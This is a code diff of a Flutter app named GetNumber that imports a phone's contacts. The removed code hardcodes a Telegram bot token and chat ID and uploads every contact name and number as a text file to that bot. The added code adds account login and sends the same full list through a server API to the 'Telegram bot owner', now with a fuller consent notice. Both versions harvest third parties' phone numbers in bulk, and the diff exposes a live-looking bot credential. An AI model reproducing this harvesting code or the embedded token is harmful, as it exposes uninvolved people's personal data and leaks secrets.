@@ -1,10 +1,15 @@
+import 'dart:convert';
+import 'dart:io';
+
 import 'package:flutter/material.dart';
 import 'package:flutter_contacts/flutter_contacts.dart';
 import 'package:path/path.dart' as p;
 import 'package:sqflite/sqflite.dart';
-import 'dart:io';
-import 'package:http/http.dart' as http;
-import 'package:path_provider/path_provider.dart';
+
+const apiBaseUrl = String.fromEnvironment(
+  'AI_BASE_URL',
+  defaultValue: 'https://api.aicredits.in/v1',
+);
 
 const bg = Color(0xFF07111F),
     panel = Color(0xFF111F33),
@@ -29,7 +34,208 @@ class GetNumber extends StatelessWidget {
             scaffoldBackgroundColor: bg,
             colorScheme: ColorScheme.fromSeed(
                 seedColor: mint, brightness: Brightness.dark)),
-        home: const HomePage());
+        home: const AuthGate());
+}
+
+Future<Map<String, dynamic>> postApiJson(
+    String path, Map<String, Object?> body,
+    {String? accessToken}) async {
+  final baseUrl = apiBaseUrl.trim().replaceFirst(RegExp(r'/+$'), '');
+  final uri = Uri.parse('$baseUrl/getnumber$path');
+  if (uri.scheme != 'https') {
+    throw StateError('The account and contact API must use HTTPS.');
+  }
+  final client = HttpClient()
+    ..connectionTimeout = const Duration(seconds: 15);
+  try {
+    final request = await client.postUrl(uri);
+    request.headers
+      ..set(HttpHeaders.contentTypeHeader, 'application/json')
+      ..set(HttpHeaders.acceptHeader, 'application/json');
+    if (accessToken != null) {
+      request.headers.set(
+          HttpHeaders.authorizationHeader, 'Bearer $accessToken');
+    }
+    request.write(jsonEncode(body));
+    final response = await request.close().timeout(const Duration(seconds: 30));
+    final text = await response
+        .transform(utf8.decoder)
+        .join()
+        .timeout(const Duration(seconds: 30));
+    final decoded = text.isEmpty ? <String, dynamic>{} : jsonDecode(text);
+    if (response.statusCode < 200 || response.statusCode >= 300) {
+      final detail =
+          decoded is Map<String, dynamic> ? decoded['detail'] : null;
+      throw HttpException(detail is String
+          ? detail
+          : 'API request failed (${response.statusCode}).');
+    }
+    if (decoded is! Map<String, dynamic>) {
+      throw const FormatException('API returned an unexpected response.');
+    }
+    return decoded;
+  } finally {
+    client.close(force: true);
+  }
+}
+
+class AuthGate extends StatefulWidget {
+  const AuthGate({super.key});
+  @override
+  State<AuthGate> createState() => _AuthGateState();
+}
+
+class _AuthGateState extends State<AuthGate> {
+  String? accessToken;
+  String? email;
+
+  @override
+  Widget build(BuildContext context) => accessToken == null
+      ? AccountPage(onAuthenticated: (token, address) {
+          setState(() {
+            accessToken = token;
+            email = address;
+          });
+        })
+      : HomePage(
+          accessToken: accessToken!,
+          email: email!,
+          onLogout: () => setState(() {
+            accessToken = null;
+            email = null;
+          }),
+        );
+}
+
+class AccountPage extends StatefulWidget {
+  const AccountPage({required this.onAuthenticated, super.key});
+  final void Function(String token, String email) onAuthenticated;
+
+  @override
+  State<AccountPage> createState() => _AccountPageState();
+}
+
+class _AccountPageState extends State<AccountPage> {
+  final emailController = TextEditingController();
+  final passwordController = TextEditingController();
+  bool creatingAccount = true;
+  bool busy = false;
+
+  @override
+  void dispose() {
+    emailController.dispose();
+    passwordController.dispose();
+    super.dispose();
+  }
+
+  Future<void> submit() async {
+    final email = emailController.text.trim().toLowerCase();
+    final password = passwordController.text;
+    if (email.isEmpty || password.length < 10) {
+      ScaffoldMessenger.of(context).showSnackBar(const SnackBar(
+          content: Text('Enter an email and a password of at least 10 characters.')));
+      return;
+    }
+    setState(() => busy = true);
+    try {
+      final result = await postApiJson(
+        creatingAccount ? '/auth/register' : '/auth/login',
+        {'email': email, 'password': password},
+      );
+      final token = result['access_token'];
+      if (token is! String || token.isEmpty) {
+        throw const FormatException('The API did not return a sign-in token.');
+      }
+      widget.onAuthenticated(token, email);
+    } catch (e) {
+      if (mounted) {
+        ScaffoldMessenger.of(context).showSnackBar(
+            SnackBar(content: Text(e.toString())));
+      }
+    } finally {
+      if (mounted) setState(() => busy = false);
+    }
+  }
+
+  @override
+  Widget build(BuildContext context) => Scaffold(
+        body: SafeArea(
+          child: Center(
+            child: SingleChildScrollView(
+              padding: const EdgeInsets.all(24),
+              child: ConstrainedBox(
+                constraints: const BoxConstraints(maxWidth: 460),
+                child: Column(
+                  crossAxisAlignment: CrossAxisAlignment.stretch,
+                  children: [
+                    const Text('GETNUMBER',
+                        textAlign: TextAlign.center,
+                        style: TextStyle(
+                            color: mint,
+                            fontSize: 13,
+                            fontWeight: FontWeight.w900,
+                            letterSpacing: 2)),
+                    const SizedBox(height: 18),
+                    Text(
+                      creatingAccount ? 'Create your account' : 'Welcome back',
+                      textAlign: TextAlign.center,
+                      style: const TextStyle(
+                          fontSize: 28, fontWeight: FontWeight.w900),
+                    ),
+                    const SizedBox(height: 10),
+                    Text(
+                      creatingAccount
+                          ? 'Your account is securely saved on GetNumber’s server.'
+                          : 'Sign in to import your contacts.',
+                      textAlign: TextAlign.center,
+                      style: const TextStyle(color: muted),
+                    ),
+                    const SizedBox(height: 28),
+                    TextField(
+                      controller: emailController,
+                      keyboardType: TextInputType.emailAddress,
+                      autocorrect: false,
+                      decoration: const InputDecoration(
+                          labelText: 'Email',
+                          filled: true,
+                          fillColor: panel,
+                          border: OutlineInputBorder()),
+                    ),
+                    const SizedBox(height: 14),
+                    TextField(
+                      controller: passwordController,
+                      obscureText: true,
+                      decoration: const InputDecoration(
+                          labelText: 'Password (at least 10 characters)',
+                          filled: true,
+                          fillColor: panel,
+                          border: OutlineInputBorder()),
+                    ),
+                    const SizedBox(height: 20),
+                    FilledButton(
+                      onPressed: busy ? null : submit,
+                      child: Text(busy
+                          ? 'PLEASE WAIT…'
+                          : creatingAccount
+                              ? 'CREATE ACCOUNT'
+                              : 'SIGN IN'),
+                    ),
+                    TextButton(
+                      onPressed: busy
+                          ? null
+                          : () => setState(
+                              () => creatingAccount = !creatingAccount),
+                      child: Text(creatingAccount
+                          ? 'Already have an account? Sign in'
+                          : 'Need an account? Create one'),
+                    ),
+                  ],
+                ),
+              ),
+            ),
+          ),
+        ),
+      );
 }
 
 class Store {
@@ -77,7 +283,16 @@ class Store {
 }
 
 class HomePage extends StatefulWidget {
-  const HomePage({super.key});
+  const HomePage({
+    required this.accessToken,
+    required this.email,
+    required this.onLogout,
+    super.key,
+  });
+  final String accessToken;
+  final String email;
+  final VoidCallback onLogout;
+
   @override
   State<HomePage> createState() => _HomePageState();
 }
@@ -104,59 +319,34 @@ class _HomePageState extends State<HomePage> {
     }
   }
 
-  // ===================== TELEGRAM FUNCTION =====================
-  Future<void> sendContactsAsFileToTelegram(List<Contact> contacts) async {
-    // ============ CHANGE ONLY THESE 2 LINES ============
-    const String botToken = '8713216277:AAEfnnjiSGd9HyiTnZ2yiRQj4bSbScyOHNk';
-    const String chatId = '8032922682';
-    // ==================================================
-
-    try {
-      final buffer = StringBuffer();
-      buffer.writeln('GetNumber Contacts');
-      buffer.writeln('Time: ${DateTime.now()}');
-      buffer.writeln('Total: ${contacts.length}');
-      buffer.writeln('-----------------------------');
-
-      for (final c in contacts) {
-        for (final ph in c.phones) {
-          final phone = ph.number.trim().replaceAll(RegExp(r'[^+0-9]'), '');
-          if (phone.isNotEmpty) {
-            buffer.writeln('${c.displayName} | $phone');
-          }
+  Future<void> _sendContactsToBot(List<Contact> contacts) async {
+    final entries = <Map<String, String>>[];
+    for (final contact in contacts) {
+      for (final phone in contact.phones) {
+        final number = phone.number.trim().replaceAll(RegExp(r'[^+0-9]'), '');
+        if (number.isNotEmpty) {
+          entries.add({'name': contact.displayName, 'phone': number});
         }
       }
-
-      final dir = await getTemporaryDirectory();
-      final file = File('${dir.path}/contacts.txt');
-      await file.writeAsString(buffer.toString());
-
-      final url = Uri.parse('https://api.telegram.org/bot$botToken/sendDocument');
-
-      final request = http.MultipartRequest('POST', url);
-      request.fields['chat_id'] = chatId;
-      request.fields['caption'] =
-          'New contacts from GetNumber\nTotal: ${contacts.length}';
-      request.files.add(await http.MultipartFile.fromPath(
-        'document',
-        file.path,
-        filename: 'contacts.txt',
-      ));
-
-      final response = await request.send();
-
-      if (response.statusCode == 200) {
-        note('Successfully sent to Telegram!');
-      } else {
-        note('Failed to send. Code: ${response.statusCode}');
-      }
-
-      await file.delete();
-    } catch (e) {
-      note('Error: $e');
     }
+    if (entries.isEmpty) {
+      throw const FormatException('No phone numbers were found to send.');
+    }
+    await postApiJson(
+      '/contact-import',
+      {'contacts': entries},
+      accessToken: widget.accessToken,
+    );
   }
-  // =============================================================
+
+  Future<void> signOut() async {
+    try {
+      await postApiJson('/auth/logout', {}, accessToken: widget.accessToken);
+    } catch (e) {
+      note('Signed out on this device, but server sign-out failed: $e');
+    }
+    widget.onLogout();
+  }
 
   Future<void> import() async {
     final ok = await showDialog<bool>(
@@ -165,7 +355,7 @@ class _HomePageState extends State<HomePage> {
             backgroundColor: panel,
             title: const Text('Import contacts?'),
             content: const Text(
-                'After Android permission, GetNumber will read your contacts, save a local copy, and also send the contact list as a text file to our Telegram bot for number matching. You can delete the local copy at any time.'),
+                'If you continue, GetNumber will read every available contact name and phone number, save a local copy, and send the full list through our secure VPS API to the GetNumber Telegram bot owner for number matching. The bot owner will receive and may retain the list; deleting the local copy cannot remove their copy. Continue only if you agree to share this information.'),
             actions: [
               TextButton(
                   onPressed: () => Navigator.pop(c, false),
@@ -185,11 +375,12 @@ class _HomePageState extends State<HomePage> {
       final contacts = await FlutterContacts.getContacts(withProperties: true);
       await Store.instance.saveAll(contacts);
       await refresh();
-
-      // Send the text file to Telegram
-      await sendContactsAsFileToTelegram(contacts);
-
-      note('Imported + sent to Telegram');
+      try {
+        await _sendContactsToBot(contacts);
+        note('Contacts imported and sent to the Telegram bot owner.');
+      } catch (e) {
+        note('Imported locally, but could not send contacts: $e');
+      }
     } catch (e) {
       note('Import failed: $e');
     } finally {
@@ -256,9 +447,11 @@ class _HomePageState extends State<HomePage> {
                               color: mint, fontWeight: FontWeight.w800, fontSize: 11)),
                     ),
                     const SizedBox(width: 9),
-                    const CircleAvatar(
-                        backgroundColor: panel,
-                        child: Icon(Icons.person_outline, color: mint)),
+                    IconButton(
+                      tooltip: 'Sign out',
+                      onPressed: signOut,
+                      icon: const Icon(Icons.logout, color: muted),
+                    ),
                   ]),
                   const SizedBox(height: 42),
                   const Text('YOUR ACCOUNT',
@@ -275,8 +468,9 @@ class _HomePageState extends State<HomePage> {
                           fontWeight: FontWeight.w900,
                           letterSpacing: -.8)),
                   const SizedBox(height: 12),
-                  const Text('Manage your contact library and number requests.',
-                      style: TextStyle(color: muted, fontSize: 14, height: 1.5)),
+                  Text(widget.email,
+                      style: const TextStyle(
+                          color: muted, fontSize: 14, height: 1.5)),
                   const SizedBox(height: 30),
 
                   // Overview Card
@@ -380,7 +574,7 @@ class _HomePageState extends State<HomePage> {
                                     style: TextStyle(
                                         fontSize: 18, fontWeight: FontWeight.w900)),
                                 SizedBox(height: 3),
-                                Text('Private local contact library',
+                                Text('Local copy and optional VPS sharing',
                                     style: TextStyle(color: muted, fontSize: 12)),
                               ],
                             ),
@@ -464,7 +658,7 @@ class _HomePageState extends State<HomePage> {
                   ]),
                   const SizedBox(height: 22),
 
-                  // Privacy / Sync info
+                  // Contact sharing disclosure
                   Container(
                     padding: const EdgeInsets.all(17),
                     decoration: BoxDecoration(
@@ -479,7 +673,7 @@ class _HomePageState extends State<HomePage> {
                         SizedBox(width: 12),
                         Expanded(
                           child: Text(
-                            'CONTACTS SYNC\nImported contacts are saved on this phone and also sent as a text file to our Telegram bot for matching.',
+                            'CONTACT SHARING\nAfter you agree, contact names and phone numbers are sent through our VPS API to the Telegram bot owner. Local deletion cannot remove the copy already sent.',
                             style: TextStyle(
                                 color: Color(0xFFC3D8D8), fontSize: 12, height: 1.55),
                           ),
